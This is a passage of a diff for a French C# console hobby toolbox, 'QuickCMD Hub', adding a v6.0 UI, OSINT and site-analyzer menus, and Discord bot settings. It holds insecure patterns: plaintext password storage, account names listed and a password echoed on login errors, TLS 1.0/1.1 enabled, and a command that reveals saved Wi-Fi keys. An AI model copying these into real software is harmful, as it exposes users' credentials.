@@ -9,7 +9,10 @@ using System.Net.NetworkInformation;
 using System.Net.Sockets;
 using System.Runtime.InteropServices;
 using System.Text;
+using System.Text.RegularExpressions;
+using System.Net.WebSockets;
 using System.Threading;
+using System.Threading.Tasks;
 
 namespace QuickCMD
 {
@@ -19,6 +22,9 @@ namespace QuickCMD
         [DllImport("kernel32.dll")] static extern bool SetConsoleTextAttribute(IntPtr h, ushort w);
         [DllImport("kernel32.dll")] static extern bool GetConsoleMode(IntPtr h, out uint m);
         [DllImport("kernel32.dll")] static extern bool SetConsoleMode(IntPtr h, uint m);
+        [DllImport("kernel32.dll")] static extern bool AllocConsole();
+        [DllImport("kernel32.dll")] static extern uint SetThreadExecutionState(uint es);
+        const uint ES_CONTINUOUS=0x80000000, ES_SYSTEM_REQUIRED=0x00000001, ES_DISPLAY_REQUIRED=0x00000002;
         const int STD_OUTPUT_HANDLE = -11;
         const uint ENABLE_VIRTUAL_TERMINAL_PROCESSING = 0x0004;
         static IntPtr ch;
@@ -36,16 +42,21 @@ namespace QuickCMD
         static string logDir = Environment.GetFolderPath(Environment.SpecialFolder.LocalApplicationData) + "\\QuickCMD\\logs";
         static bool apiRunning = false;
         static Thread apiThread;
+        static bool discordBotRunning = false;
+        static Thread discordBotThread;
+        static string discordBotToken = "";
+        static string discordBotPrefix = "!";
+        static string discordBotOwnerId = "";
         static Thread discordThread;
         static bool discordRunning = false;
         static string discordClientId = "1508202050159251506";
         static string webhookUrl = "";
         static string discordBtn1L = "GitHub";
-        static string discordBtn1U = "https://github.com/quickcmd/quickcmd";
+        static string discordBtn1U = "https://github.com/Mc4oiLeVrai/QuickCMD";
         static string discordBtn2L = "";
         static string discordBtn2U = "";
-        static string autoUpdateUrl = "https://github.com/quickcmd/quickcmd/releases/latest/download/QuickCMD.exe";
-        static string versionUrl = "https://raw.githubusercontent.com/quickcmd/quickcmd/main/version.txt";
+        static string autoUpdateUrl = "https://github.com/Mc4oiLeVrai/QuickCMD/releases/latest/download/QuickCMD.exe";
+        static string versionUrl = "https://raw.githubusercontent.com/Mc4oiLeVrai/QuickCMD/main/version.txt";
         static string currentVersion = "5.0";
         static string bgPath = "";
         static ConsoleColor[,] bgPix;
@@ -64,11 +75,26 @@ namespace QuickCMD
         };
 
         static void Main(string[] a) {
-            ch = GetStdHandle(STD_OUTPUT_HANDLE); Console.CursorVisible = false; Console.Title = "QuickCMD Hub v5.0";
+            AllocConsole();
+            ch = GetStdHandle(STD_OUTPUT_HANDLE); Console.CursorVisible = false; Console.Title = "QuickCMD Hub v6.0";
+            ApplyTheme(themes[curTheme]); Console.Clear();
             uint mode; if(GetConsoleMode(ch,out mode)) SetConsoleMode(ch,mode|ENABLE_VIRTUAL_TERMINAL_PROCESSING);
             ServicePointManager.SecurityProtocol = (SecurityProtocolType)(3072 | 768 | 192); // TLS 1.2 + 1.1 + 1.0
             if (a.Length > 0 && a[0] == "/cmd") { LaunchPlainCMD(); return; }
-            if (a.Length > 0 && a[0] == "/hack") { LoadConfigs(); ApplyTheme(themes[curTheme]); RunFakeScan(); return; }
+            if (a.Length > 0) {
+                LoadConfigs();
+                string ar=a[0].ToLower();
+                if(ar=="/hack"){ApplyTheme(themes[curTheme]);RunFakeScan();return;}
+                if(ar=="/discord"){ApplyTheme(themes[curTheme]);RunDiscordRPC();return;}
+                if(ar=="/quest"){ApplyTheme(themes[curTheme]);RunDiscordController();return;}
+                if(ar=="/dino"){ApplyTheme(themes[curTheme]);RunDino();return;}
+                if(ar=="/osint"){ApplyTheme(themes[curTheme]);RunOSINTUsername();return;}
+                if(ar=="/matrix"){ApplyTheme(themes[curTheme]);RunMatrixRain();return;}
+                if(ar=="/fps"){ApplyTheme(themes[curTheme]);RunFPSBoost();return;}
+                if(ar=="/clean"){ApplyTheme(themes[curTheme]);RunCleanTemp();return;}
+                if(ar=="/snake"){ApplyTheme(themes[curTheme]);RunSnake();return;}
+                if(ar=="/info"){ApplyTheme(themes[curTheme]);RunPCInfo();return;}
+            }
             if (a.Length > 1 && a[0] == "/theme") { int t; curTheme = int.TryParse(a[1], out t) && t >= 0 && t < themes.Length ? t : 0; }
             LoadConfigs();
             while (true) { ShowLogin(); if (!loggedIn) continue; ShowSplash(); MainMenuLoop(); }
@@ -97,17 +123,20 @@ namespace QuickCMD
                     Console.SetCursorPosition(Math.Max(0, (Console.WindowWidth - art[i].Length) / 2), 2 + i);
                     Console.Write(art[i]); Thread.Sleep(80);
                 }
-                SetConsoleTextAttribute(ch, hi);
-                Console.SetCursorPosition(Math.Max(0, (Console.WindowWidth - 30) / 2), 9);
-                Console.Write("SYSTEME SECURISE - IDENTIFICATION REQUISE");
-                Re();
-                Console.SetCursorPosition(Math.Max(0, (Console.WindowWidth - 30) / 2), 10);
-                Console.ForegroundColor = ConsoleColor.DarkGray;
-                Console.Write("[C] Creer un compte  |  [ESC] Quitter");
-                Re();
+                int bx = Math.Max(0, (Console.WindowWidth - BW) / 2);
+                Console.SetCursorPosition(bx, 9);
+                Console.ForegroundColor = ConsoleColor.DarkGray; Console.Write(D_TL+new string(D_H[0],BW-2)+D_TR); Re();
+                Console.SetCursorPosition(bx, 10);
+                Console.Write(D_V+"  SYSTEME SECURISE - IDENTIFICATION REQUISE"+new string(' ',BW-46)+D_V);
+                Console.SetCursorPosition(bx, 11);
+                Console.ForegroundColor = ConsoleColor.DarkGray; Console.Write(D_L+new string(D_H[0],BW-2)+D_R); Re();
+                Console.SetCursorPosition(bx, 12);
+                Console.Write(D_V+"  [C] Creer un compte  [ESC] Quitter"+new string(' ',BW-38)+D_V);
+                Console.SetCursorPosition(bx, 13);
+                Console.ForegroundColor = ConsoleColor.DarkGray; Console.Write(D_BL+new string(D_H[0],BW-2)+D_BR); Re();
                 string user = "", pass = "";
-                Console.SetCursorPosition(Math.Max(0, (Console.WindowWidth - 30) / 2), 12);
-                Console.Write("Utilisateur : ");
+                Console.SetCursorPosition(bx+2, 15);
+                Console.Write(D_V+"  Utilisateur : ");
                 Console.CursorVisible = true;
                 user = Console.ReadLine();
                 Console.CursorVisible = false;
@@ -116,8 +145,8 @@ namespace QuickCMD
                     ShowCreateAccount(); LoadAccounts(); continue;
                 }
                 user = user.Trim();
-                Console.SetCursorPosition(Math.Max(0, (Console.WindowWidth - 30) / 2), 13);
-                Console.Write("Mot de passe : ");
+                Console.SetCursorPosition(bx+2, 16);
+                Console.Write(D_V+"  Mot de passe : ");
                 ConsoleKeyInfo k;
                 while (true) {
                     k = Console.ReadKey(true);
@@ -128,13 +157,13 @@ namespace QuickCMD
                 }
                 if (CheckAccount(user, pass)) { loggedIn = true; loggedUser = user; return; }
                 tentatives++;
-                Console.SetCursorPosition(Math.Max(0, (Console.WindowWidth - 30) / 2), 15);
-                Console.ForegroundColor = ConsoleColor.Red; Console.Write("ACCES REFUSE - TENTATIVE " + tentatives + "/3"); Re();
-                Console.SetCursorPosition(Math.Max(0, (Console.WindowWidth - 30) / 2), 16);
+                Console.SetCursorPosition(bx+2, 18);
+                Console.ForegroundColor = ConsoleColor.Red; Console.Write(D_V+"  ACCES REFUSE - TENTATIVE "+tentatives+"/3"+new string(' ',BW-33)+D_V); Re();
+                Console.SetCursorPosition(bx+2, 19);
                 Console.ForegroundColor = ConsoleColor.DarkGray;
                 string accts = "";
                 foreach (string a in accounts) { string[] p = a.Split('|'); accts += (accts.Length>0?", ":"") + p[0]; }
-                Console.Write("Comptes: " + accts); Re();
+                Console.Write(D_V+"  Comptes: "+accts+new string(' ',BW-13-accts.Length)+D_V); Re();
                 Thread.Sleep(2000);
             }
             Console.Clear();
@@ -160,21 +189,26 @@ namespace QuickCMD
                 Console.Write(art[i]); Thread.Sleep(80);
             }
             SetConsoleTextAttribute(ch, hi);
-            Console.SetCursorPosition(Math.Max(0, (Console.WindowWidth - 30) / 2), 9);
-            Console.Write("BIENVENUE - PREMIERE CONNEXION");
+            int bx2 = Math.Max(0, (Console.WindowWidth - BW) / 2);
+            Console.SetCursorPosition(bx2, 9);
+            Console.Write(D_TL+new string(D_H[0],BW-2)+D_TR);
+            Console.SetCursorPosition(bx2, 10);
+            Console.Write(D_V+"  BIENVENUE - PREMIERE CONNEXION"+new string(' ',BW-36)+D_V);
+            Console.SetCursorPosition(bx2, 11);
+            Console.Write(D_L+new string(D_H[0],BW-2)+D_R);
             Re();
             Console.ForegroundColor = ConsoleColor.Yellow;
-            Console.SetCursorPosition(Math.Max(0, (Console.WindowWidth - 36) / 2), 11);
-            Console.Write("Creez votre compte administrateur :");
+            Console.SetCursorPosition(bx2+2, 13);
+            Console.Write(D_V+"  Creez votre compte administrateur :"+new string(' ',BW-40)+D_V);
             Re();
-            Console.SetCursorPosition(Math.Max(0, (Console.WindowWidth - 30) / 2), 13);
-            Console.Write("Utilisateur : ");
+            Console.SetCursorPosition(bx2+2, 15);
+            Console.Write(D_V+"  Utilisateur : ");
             Console.CursorVisible = true;
             string user = Console.ReadLine();
             if(string.IsNullOrWhiteSpace(user)) user = "admin";
             Console.CursorVisible = false;
-            Console.SetCursorPosition(Math.Max(0, (Console.WindowWidth - 30) / 2), 14);
-            Console.Write("Mot de passe : ");
+            Console.SetCursorPosition(bx2+2, 16);
+            Console.Write(D_V+"  Mot de passe : ");
             string pass = "";
             ConsoleKeyInfo k;
             while (true) {
@@ -184,8 +218,8 @@ namespace QuickCMD
                 if (k.Key == ConsoleKey.Backspace && pass.Length > 0) { pass = pass.Substring(0, pass.Length - 1); Console.Write("\b \b"); }
                 else if (k.Key != ConsoleKey.Backspace && k.KeyChar >= 32 && k.KeyChar <= 126) { pass += k.KeyChar; Console.Write("*"); }
             }
-            Console.SetCursorPosition(Math.Max(0, (Console.WindowWidth - 30) / 2), 15);
-            Console.Write("Confirmer : ");
+            Console.SetCursorPosition(bx2+2, 17);
+            Console.Write(D_V+"  Confirmer : ");
             string p2 = "";
             while (true) {
                 k = Console.ReadKey(true);
@@ -196,15 +230,15 @@ namespace QuickCMD
             }
             Console.WriteLine();
             if(pass != p2) {
-                Console.SetCursorPosition(Math.Max(0, (Console.WindowWidth - 30) / 2), 17);
-                Console.ForegroundColor = ConsoleColor.Red; Console.Write("Mots de passe differents. Utilisation de: " + pass); Re();
+                Console.SetCursorPosition(bx2+2, 19);
+                Console.ForegroundColor = ConsoleColor.Red; Console.Write(D_V+"  Mots de passe differents. Utilisation de: "+pass+new string(' ',BW-55)+D_V); Re();
                 Thread.Sleep(1500);
             }
             accounts = new string[] { user + "|" + pass + "|admin|" + DateTime.Now.ToString("yyyy-MM-dd") };
             SaveAccounts();
             loggedIn = true; loggedUser = user; loggedRole = "admin";
-            Console.SetCursorPosition(Math.Max(0, (Console.WindowWidth - 30) / 2), 18);
-            Console.ForegroundColor = ConsoleColor.Green; Console.Write("Compte administrateur cree !"); Re();
+            Console.SetCursorPosition(bx2+2, 21);
+            Console.ForegroundColor = ConsoleColor.Green; Console.Write("  "+D_V+"  Compte administrateur cree !"+new string(' ',BW-34)+D_V); Re();
             Thread.Sleep(1000);
         }
 
@@ -306,6 +340,15 @@ namespace QuickCMD
                         discordBtn1L=parts[0]; discordBtn1U=parts[1];
                         discordBtn2L=parts[2]; discordBtn2U=parts[3];
                     }
+                } catch {}
+            }
+            string botFile=appDir+"\\bot_config.txt";
+            if(File.Exists(botFile)) {
+                try {
+                    string[] parts=File.ReadAllText(botFile).Trim().Split('|');
+                    if(parts.Length>=1) discordBotToken=parts[0];
+                    if(parts.Length>=2) discordBotPrefix=parts[1];
+                    if(parts.Length>=3) discordBotOwnerId=parts[2];
                 } catch {}
             }
         }
@@ -463,15 +506,23 @@ namespace QuickCMD
                 @" | | | | | | | |/ __| _ \ |) | |\/| | | | |",
                 @" | |_| | |_| | | (__| __/ __/| |  | | |_| |",
                 @"  \__\_\\__,_|_|\___|_| |___||_|  |_|____/ ",
-                @"                Hub v5.0                    "
+                @"                Hub v6.0                    "
             };
             ushort ac = ColorToAttr(themes[curTheme].A, ConsoleColor.Black);
             ushort n = ColorToAttr(themes[curTheme].F, ConsoleColor.Black);
+            int sx = Math.Max(0, (Console.WindowWidth - BW) / 2);
+            Console.SetCursorPosition(sx, 1);
+            Console.Write(D_TL+new string(D_H[0],BW-2)+D_TR);
             for (int i = 0; i < art.Length; i++) {
+                Console.SetCursorPosition(sx, 2 + i);
+                Console.Write(D_V);
                 SetConsoleTextAttribute(ch, i < 5 ? ac : n);
-                Console.SetCursorPosition(Math.Max(0, (Console.WindowWidth - art[i].Length) / 2), 3 + i);
-                Console.Write(art[i]); Thread.Sleep(60);
+                Console.Write("  "+art[i].TrimEnd()+new string(' ',BW-4-art[i].TrimEnd().Length));
+                SetConsoleTextAttribute(ch, n);
+                Console.Write(D_V);
             }
+            Console.SetCursorPosition(sx, 2 + art.Length);
+            Console.Write(D_BL+new string(D_H[0],BW-2)+D_BR);
             PlayMelody(new int[]{262,294,330,349,392,440,494,523},70);
             Console.SetCursorPosition(0, Console.WindowHeight - 1);
             SetConsoleTextAttribute(ch, ColorToAttr(ConsoleColor.DarkGray, ConsoleColor.Black));
@@ -494,24 +545,29 @@ namespace QuickCMD
         static void MainMenuLoop() {
             string[] adminItems = { "Systeme & Gaming", "Reseau & Internet", "Securite", "Fun / Cyber / Jeux", "Dev & Minecraft",
                                "IA / Assistant", "Cyberpunk", "Toolbox", "USB / Portable", "Reseau Fun", "Creatifs / Sims",
-                               "Extensions & Avance", "Themes", "A propos" };
+                               "Extensions & Avance", "OSINT / Renseignement", "Themes", "A propos" };
             string[] userItems = { "Systeme & Gaming", "Reseau & Internet", "Fun / Cyber / Jeux", "Dev & Minecraft",
-                               "IA / Assistant", "Cyberpunk", "Toolbox", "USB / Portable", "Reseau Fun", "Creatifs / Sims",
-                               "Themes", "A propos" };
+                               "IA / Assistant", "Cyberpunk", "Toolbox", "USB / Portable", "Reseau Fun",
+                               "OSINT / Renseignement", "Creatifs / Sims", "Themes", "A propos" };
             string[] items = (loggedRole == "admin") ? adminItems : userItems;
             int sel = 0;
             while (true) {
-                ApplyTheme(themes[curTheme]); Console.Clear(); DrawTitle("QUICKCMD HUB v5.0"+(loggedRole=="admin"?"":" [MODE INVITE]"));
+                ApplyTheme(themes[curTheme]); Console.Clear(); DrawTitle("QUICKCMD HUB v6.0"+(loggedRole=="admin"?"":" [MODE INVITE]"));
                 Console.WriteLine();
                 for (int i = 0; i < items.Length; i++) {
-                    Console.Write("     ");
-                    if (i == sel) { Acc(); Console.Write(">> "); Hi(); Console.WriteLine(items[i]); Re(); }
-                    else { Console.ForegroundColor=ConsoleColor.DarkGray; Console.Write("   "+(i+1)+". "); Console.ForegroundColor=themes[curTheme].F; Console.WriteLine(items[i]); }
+                    string part = (i == sel) ? " >> " : " " + (i < 9 ? " " : "") + (i+1) + ".";
+                    string pad = new string(' ', BW - 8 - items[i].Length);
+                    Console.Write("  " + D_V);
+                    if (i == sel) { Acc(); Console.Write(" >> "); Hi(); Console.Write(items[i] + pad); Re(); }
+                    else { Console.ForegroundColor = ConsoleColor.DarkGray; Console.Write(part); Console.ForegroundColor = themes[curTheme].F; Console.Write(items[i] + pad); }
+                    Console.WriteLine(D_V);
                 }
-                Console.WriteLine();
+                Console.WriteLine("  "+D_L+new string(D_H[0],BW-2)+D_R);
                 Console.ForegroundColor=ConsoleColor.DarkGray;
-                if(loggedRole=="admin") Console.WriteLine("     [H] Commandes cachees    [C] Comptes    [L] CMD    [Q] Quitter\n");
-                else Console.WriteLine("     [L] CMD    [Q] Quitter\n");
+                if(loggedRole=="admin") Console.WriteLine("  "+D_V+"  [H] Cachees  [C] Comptes  [L] CMD  [Q] Quitter"+new string(' ',BW-50)+D_V);
+                else Console.WriteLine("  "+D_V+"  [L] CMD  [Q] Quitter"+new string(' ',BW-27)+D_V);
+                Console.WriteLine("  "+D_BL+new string(D_H[0],BW-2)+D_BR);
+                DrawStatusBar();
                 var k = Console.ReadKey(true);
                 if (k.Key==ConsoleKey.UpArrow&&sel>0) sel--;
                 else if (k.Key==ConsoleKey.DownArrow&&sel<items.Length-1) sel++;
@@ -526,20 +582,30 @@ namespace QuickCMD
             }
         }
 
-        static void DrawTitle(string s) { Acc(); string l="=================================================="; Console.WriteLine(l); Hi(); Console.WriteLine(new string(' ',(l.Length-s.Length)/2)+s); Acc(); Console.WriteLine(l); Re(); }
-        static void DrawSub(string s) { Acc(); Console.WriteLine("--- "+s+" ---"); Re(); Console.WriteLine(); }
+        static int BW = 49;
+        static string D_H="\u2550", D_V="\u2551", D_TL="\u2554", D_TR="\u2557", D_BL="\u255A", D_BR="\u255D", D_L="\u2560", D_R="\u2563";
+        static void DrawTitle(string s) { string h=new string(D_H[0],BW-2); Acc(); Console.WriteLine(D_TL+h+D_TR); Hi(); Console.WriteLine(D_V+"  "+s+new string(' ',BW-4-2-s.Length)+D_V); Acc(); Console.WriteLine(D_BL+h+D_BR); Re(); }
+        static void DrawSub(string s) { Acc(); string h=new string(D_H[0],BW-4-s.Length); Console.WriteLine(D_L+D_H+D_H+" "+s+" "+h+D_R); Re(); Console.WriteLine(); }
+        static void DrawLine(string s) { Console.Write("     "+D_V+" "); Console.ForegroundColor=themes[curTheme].F; Console.WriteLine(s); Console.ForegroundColor=ConsoleColor.DarkGray; }
+        static void DrawOpt(string label, string s) { Console.Write("     "+D_V+"  "); Acc(); Console.Write("["+label+"]"); Re(); Console.WriteLine(" "+s); }
+        static void DrawStatusBar() {
+            Console.SetCursorPosition(0,Console.WindowHeight-1);
+            Console.ForegroundColor=ConsoleColor.DarkGray;
+            Console.Write(D_L+D_H+D_H+" "+loggedUser+" @ "+themes[curTheme].N+" "+D_H+D_H+" "+DateTime.Now.ToString("HH:mm")+" "+D_H+D_H+" QuickCMD v6.0 "+D_H+D_H+" "+Console.WindowWidth+"x"+Console.WindowHeight+" "+D_R);
+            Re();
+        }
         static void Any() { Console.ForegroundColor=ConsoleColor.DarkGray; Console.Write("Appuyez sur une touche..."); Console.ReadKey(true); }
         static void HandleMenu(int i) {
             if(loggedRole=="admin") {
                 if(i==0)MenuSysGame(); else if(i==1)MenuNetwork(); else if(i==2)MenuSecurite(); else if(i==3)MenuFun();
                 else if(i==4)MenuDevMC(); else if(i==5)MenuIA(); else if(i==6)MenuCyberpunk();
                 else if(i==7)MenuToolbox(); else if(i==8)MenuUSB(); else if(i==9)MenuReseauFun();
-                else if(i==10)MenuCreatif(); else if(i==11)MenuExtensions(); else if(i==12)MenuThemes(); else if(i==13)ShowAbout();
+                else if(i==10)MenuCreatif(); else if(i==11)MenuExtensions(); else if(i==12)MenuOSINT(); else if(i==13)MenuThemes(); else if(i==14)ShowAbout();
             } else {
                 if(i==0)MenuSysGame(); else if(i==1)MenuNetwork(); else if(i==2)MenuFun();
                 else if(i==3)MenuDevMC(); else if(i==4)MenuIA(); else if(i==5)MenuCyberpunk();
                 else if(i==6)MenuToolbox(); else if(i==7)MenuUSB(); else if(i==8)MenuReseauFun();
-                else if(i==9)MenuCreatif(); else if(i==10)MenuThemes(); else if(i==11)ShowAbout();
+                else if(i==9)MenuOSINT(); else if(i==10)MenuCreatif(); else if(i==11)MenuThemes(); else if(i==12)ShowAbout();
             }
         }
 
@@ -549,13 +615,17 @@ namespace QuickCMD
                 ApplyTheme(themes[curTheme]); Console.Clear(); DrawTitle(title);
                 Console.WriteLine();
                 for(int i=0;i<items.Length;i++) {
-                    Console.Write("     ");
-                    if(i==sel) { Acc(); Console.Write(">> "); Hi(); Console.Write(items[i]); Re(); }
-                    else { Console.ForegroundColor=ConsoleColor.DarkGray; Console.Write("   "); Console.ForegroundColor=themes[curTheme].F; Console.Write(items[i]); }
-                    Console.WriteLine();
+                    string part = " " + (i < 9 ? " " : "") + (i+1) + ".";
+                    string pad = new string(' ', BW - 8 - items[i].Length);
+                    Console.Write("  " + D_V);
+                    if(i==sel) { Acc(); Console.Write(" >> "); Hi(); Console.Write(items[i] + pad); Re(); }
+                    else { Console.ForegroundColor = ConsoleColor.DarkGray; Console.Write(part); Console.ForegroundColor = themes[curTheme].F; Console.Write(items[i] + pad); }
+                    Console.WriteLine(D_V);
                 }
                 Console.ForegroundColor=ConsoleColor.DarkGray;
-                Console.WriteLine("\n     [Enter] choisir  [Escape] retour");
+                Console.WriteLine("  "+D_BL+new string(D_H[0],BW-2)+D_BR);
+                Console.Write("  " + D_V + "  [Enter] choisir  [Escape] retour" + new string(' ', BW - 36) + D_V + "\n");
+                Console.Write("  " + D_BL + new string(D_H[0], BW-2) + D_BR);
                 var k=Console.ReadKey(true);
                 if(k.Key==ConsoleKey.UpArrow&&sel>0) sel--;
                 else if(k.Key==ConsoleKey.DownArrow&&sel<items.Length-1) sel++;
@@ -680,14 +750,14 @@ namespace QuickCMD
             string[] items = {"Infos Wi-Fi (profils + cles)","IP + geolocalisation","Speedtest",
                 "Scanner Wi-Fi","Monitor connexion","Diagnostic Internet",
                 "Scanner de ports","Mini panel Wi-Fi","Detecteur appareils connectes",
-                "Outil DNS (flush, lookup, set)"};
+                "Outil DNS (flush, lookup, set)","Analyseur de site Web"};
             while(true) {
                 int sel=MenuSelect("RESEAU & INTERNET", items);
                 if(sel<0) return;
                 if(sel==0)RunWifiInfo(); else if(sel==1)RunIPGeo(); else if(sel==2)RunSpeedtest();
                 else if(sel==3)RunWifiScan(); else if(sel==4)RunMonitorConn(); else if(sel==5)RunDiagNet();
                 else if(sel==6)RunPortScanner(); else if(sel==7)RunWifiPanel(); else if(sel==8)RunDeviceDetect();
-                else if(sel==9)RunDNSTool();
+                else if(sel==9)RunDNSTool(); else if(sel==10)RunSiteAnalyzer();
             }
         }
         static void RunWifiInfo(){ApplyTheme(themes[curTheme]);Console.Clear();DrawTitle("INFOS WI-FI");RunCmd("netsh wlan show profiles");Console.Write("\nCle ? (nom) : ");string p=Console.ReadLine();if(!string.IsNullOrWhiteSpace(p))RunCmd("netsh wlan show profile name=\""+p+"\" key=clear");Any();}
@@ -747,6 +817,74 @@ namespace QuickCMD
             else if(c=='2'){Console.Write("Domaine: ");string d=Console.ReadLine();if(!string.IsNullOrWhiteSpace(d))RunCmd("nslookup "+d);}
             else if(c=='3'){RunCmdAdmin("ipconfig /registerdns");Console.WriteLine("DNS re-enregistre.");}
             else if(c=='4'){RunCmd("ipconfig /displaydns");}
+            Any();
+        }
+
+        static void RunSiteAnalyzer() {
+            ApplyTheme(themes[curTheme]); Console.Clear(); DrawTitle("ANALYSEUR DE SITE WEB");
+            Console.Write("  URL (ex: https://example.com): ");
+            string url=Console.ReadLine().Trim();
+            if(url.Length==0) return;
+            if(!url.StartsWith("http")) url="https://"+url;
+            Console.Write("\n  Analyse en cours...");
+            try {
+                HttpWebRequest req=(HttpWebRequest)WebRequest.Create(url);
+                req.Method="GET"; req.UserAgent="QuickCMD/7.0"; req.Timeout=15000; req.AllowAutoRedirect=true;
+                DateTime start=DateTime.Now;
+                HttpWebResponse resp=(HttpWebResponse)req.GetResponse();
+                TimeSpan load=DateTime.Now-start;
+                string body="";
+                using(StreamReader sr=new StreamReader(resp.GetResponseStream(),Encoding.UTF8)) { body=sr.ReadToEnd(); }
+                Console.Clear(); DrawTitle("RESULTATS - "+url);
+                Console.ForegroundColor=ConsoleColor.Cyan;
+                Console.WriteLine("  [Statut]"); Re();
+                Console.WriteLine("  Code HTTP:   "+(int)resp.StatusCode+" "+resp.StatusCode);
+                Console.WriteLine("  Protocole:   "+resp.ProtocolVersion);
+                Console.WriteLine("  Temps rep.:  "+load.TotalMilliseconds.ToString("F0")+" ms");
+                Console.WriteLine("  Taille:      "+(body.Length/1024)+" KB ("+body.Length+" octets)");
+                Console.ForegroundColor=ConsoleColor.Cyan;
+                Console.WriteLine("\n  [Headers]"); Re();
+                string[] hdrKeys={"Server","Content-Type","X-Powered-By","X-AspNet-Version","Via","Age","Cache-Control","Pragma","Expires","Set-Cookie"};
+                foreach(string k in hdrKeys) {
+                    string v=resp.Headers[k];
+                    if(!string.IsNullOrEmpty(v)) Console.WriteLine("  "+k+": "+v);
+                }
+                Console.ForegroundColor=ConsoleColor.Cyan;
+                Console.WriteLine("\n  [Securite]"); Re();
+                string[] secKeys={"Strict-Transport-Security","X-Frame-Options","X-Content-Type-Options","Content-Security-Policy","X-XSS-Protection","Referrer-Policy","Permissions-Policy"};
+                foreach(string k in secKeys) {
+                    string v=resp.Headers[k];
+                    if(!string.IsNullOrEmpty(v)) Console.WriteLine("  "+k+": "+v); else Console.WriteLine("  "+k+": (absent)");
+                }
+                string title=Regex.Match(body,"<title[^>]*>([^<]+)</title>").Groups[1].Value;
+                string desc=Regex.Match(body,"<meta[^>]*name=[\"']description[\"'][^>]*content=[\"']([^\"']*)[\"']",RegexOptions.IgnoreCase).Groups[1].Value;
+                if(desc=="") desc=Regex.Match(body,"<meta[^>]*content=[\"']([^\"']*)[\"'] [^>]*name=[\"']description[\"']",RegexOptions.IgnoreCase).Groups[1].Value;
+                Console.ForegroundColor=ConsoleColor.Cyan;
+                Console.WriteLine("\n  [Page]"); Re();
+                Console.WriteLine("  Titre:   "+(title!=""?title:"(aucun)"));
+                Console.WriteLine("  Desc.:   "+(desc!=""?desc:"(aucune)"));
+                int links=Regex.Matches(body,"<a [^>]*href=[\"']https?://").Count;
+                int intern=Regex.Matches(body,"<a [^>]*href=[\"']/").Count;
+                int scripts=Regex.Matches(body,"<script[> ]").Count;
+                int styles=Regex.Matches(body,"<link [^>]*rel=[\"']stylesheet[\"']",RegexOptions.IgnoreCase).Count;
+                Console.WriteLine("  Liens ext.: "+links+" | Internes: "+intern);
+                Console.WriteLine("  Scripts:    "+scripts+" | Styles: "+styles);
+                string ipv4="";
+                try { IPAddress[] addrs=Dns.GetHostAddresses(new Uri(url).Host); foreach(IPAddress a in addrs) { if(a.AddressFamily==AddressFamily.InterNetwork) { ipv4=a.ToString(); break; } } } catch {}
+                if(ipv4!="") { Console.ForegroundColor=ConsoleColor.Cyan; Console.WriteLine("\n  [Reseau]"); Re(); Console.WriteLine("  IP:   "+ipv4); }
+                string report="Analyse de site: "+url+"\n  Statut: "+(int)resp.StatusCode+"\n  Temps: "+load.TotalMilliseconds.ToString("F0")+" ms\n  Taille: "+(body.Length/1024)+" KB";
+                LogOSINT("SiteAnalyzer",url,report);
+                OSINTSave(report,"site_"+new Uri(url).Host.Replace(".","_"));
+            } catch(WebException wex) {
+                Console.WriteLine("\n  ERREUR");
+                if(wex.Response!=null) {
+                    int c=(int)((HttpWebResponse)wex.Response).StatusCode;
+                    Console.WriteLine("  Code HTTP: "+c);
+                } else if(wex.Status==WebExceptionStatus.Timeout) Console.WriteLine("  Timeout - le site ne repond pas");
+                else if(wex.Status==WebExceptionStatus.NameResolutionFailure) Console.WriteLine("  DNS - nom de domaine introuvable");
+                else if(wex.Status==WebExceptionStatus.ConnectFailure) Console.WriteLine("  Connexion refusee");
+                else Console.WriteLine("  "+wex.Message);
+            } catch(Exception ex) { Console.WriteLine("\n  ERREUR: "+ex.Message); }
             Any();
         }
 
@@ -836,7 +974,7 @@ namespace QuickCMD
                 else Console.WriteLine("  "+c+": not found");}
         }
         static void RunFakeBIOS(){ApplyTheme(themes[curTheme]);Console.Clear();Console.ForegroundColor=ConsoleColor.Gray;
-            string[] bios={"QuickCMD BIOS v5.0 (C) 2026","","CPU: Intel(r) Core(tm) @ "+rng.Next(2,5)+"."+rng.Next(0,9)+"GHz","RAM: "+rng.Next(4,32)+" GB OK","","SATA: SSD 256GB","SATA: HDD 1TB","USB: Detected","","Initialisation...","","Press DEL to enter Setup","Press F12 for Boot Menu","Press ESC to skip...","","Starting Windows..."};
+            string[] bios={"QuickCMD BIOS v6.0 (C) 2026","","CPU: Intel(r) Core(tm) @ "+rng.Next(2,5)+"."+rng.Next(0,9)+"GHz","RAM: "+rng.Next(4,32)+" GB OK","","SATA: SSD 256GB","SATA: HDD 1TB","USB: Detected","","Initialisation...","","Press DEL to enter Setup","Press F12 for Boot Menu","Press ESC to skip...","","Starting Windows..."};
             foreach(string l in bios){if(Console.KeyAvailable){Console.ReadKey(true);break;}Console.WriteLine("  "+l);Thread.Sleep(rng.Next(200,600));}Re();Any();
         }
         static void RunFakeWinUpdate(){ApplyTheme(themes[curTheme]);Console.Clear();DrawTitle("WINDOWS UPDATE");
@@ -1083,12 +1221,12 @@ namespace QuickCMD
         //  DEV & MINECRAFT
         // ================================================================
         static void MenuDevMC() {
-            string[] items = {"Lanceur VS Code + dossier","Menu Git (status/add/commit/push)","Generateur de projets (template)","Minecraft: Launcher Fabric/Forge","Minecraft: Auto backup serveur","Createur de fichiers","Installer outils dev (winget)"};
+            string[] items = {"Lanceur VS Code + dossier","Menu Git (status/add/commit/push)","Generateur de projets (template)","Minecraft: Launcher Fabric/Forge","Minecraft: Auto backup serveur","Minecraft: Serveur local","Createur de fichiers","Installer outils dev (winget)","Compiler APK Android"};
             while(true) {
                 int sel=MenuSelect("DEV & MINECRAFT", items);
                 if(sel<0) return;
                 if(sel==0)RunVSLaunch(); else if(sel==1)RunGitMenu(); else if(sel==2)RunProjetGen();
-                else if(sel==3)RunMinecraftMC(); else if(sel==4)RunMinecraftBackup(); else if(sel==5)RunFileCreator(); else if(sel==6)RunDevInstall();
+                else if(sel==3)RunMinecraftMC(); else if(sel==4)RunMinecraftBackup(); else if(sel==5)RunMinecraftServer(); else if(sel==6)RunFileCreator(); else if(sel==7)RunDevInstall(); else if(sel==8)RunAndroidBuild();
             }
         }
 
@@ -1133,6 +1271,77 @@ namespace QuickCMD
             int c=0;foreach(string f in Directory.GetFiles(src,"*",SearchOption.AllDirectories)){string rel=f.Substring(src.Length).TrimStart('\\');string dest=Path.Combine(dst,rel);Directory.CreateDirectory(Path.GetDirectoryName(dest));try{File.Copy(f,dest,true);c++;}catch{}}
